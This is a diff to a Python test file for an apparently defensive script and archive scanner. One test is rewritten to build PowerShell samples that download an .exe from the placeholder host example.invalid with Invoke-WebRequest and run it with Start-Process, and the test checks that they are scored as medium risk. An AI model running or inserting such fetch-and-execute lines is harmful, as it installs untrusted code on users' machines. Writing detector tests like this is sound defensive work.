@@ -21,7 +21,6 @@ import zlib
 from unittest import mock
 
 from tests import _env
-from tests import benign_corpus as BC
 from tests.test_bypasses import BAD, scan, why, write, zip_bytes
 from tests.test_dotnet_bundle import bundle
 from tests.test_electron_code import asar
@@ -326,13 +325,8 @@ def total(members, app=False):
 
 class Totals(unittest.TestCase):
     def test_a_project_with_a_few_medium_scripts_is_not_high(self):
-        d = _env.work_dir('project')
-        BC.build(d)
-        medium = []
-        for n in ('nightly-maintenance.ps1', 'install-dev-tools.ps1'):
-            with open(os.path.join(d, n), 'rb') as f:
-                medium.append((n, f.read()))
-        medium.append(('tools/setup.ps1', medium[1][1] + b'\n# another one\n'))
+        get = b'Invoke-WebRequest https://example.invalid/%s.exe -OutFile setup.exe\nStart-Process setup.exe\n'
+        medium = [(n, get % n[-9:-4].encode()) for n in ('nightly.ps1', 'install.ps1', 'tools/setup.ps1')]
         self.assertTrue(all(20 <= rate(n, b)['score'] < 45 for n, b in medium))
         r = rate('project.zip', zip_bytes([('README.txt', GOOD)] + medium))
         self.assertEqual(r['level'], 'medium', (r['score'], why(r)))
